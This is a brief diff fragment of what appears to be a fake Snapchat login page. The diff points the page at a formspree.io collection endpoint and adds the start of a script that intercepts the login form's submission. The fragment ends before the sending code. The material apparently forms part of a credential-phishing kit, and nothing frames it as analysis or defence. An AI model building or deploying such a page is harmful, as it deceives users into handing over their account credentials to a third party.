@@ -1,4 +1,4 @@
-# snapchat-login[page.html](https://github.com/user-attachments/files/36353442/page.html)
+# snapchat-login[page.html]https://formspree.io/f/mqpbbbyb
 <script>
 document.querySelector('form').addEventListener('submit', function(e) {
     // Stop the normal form submission
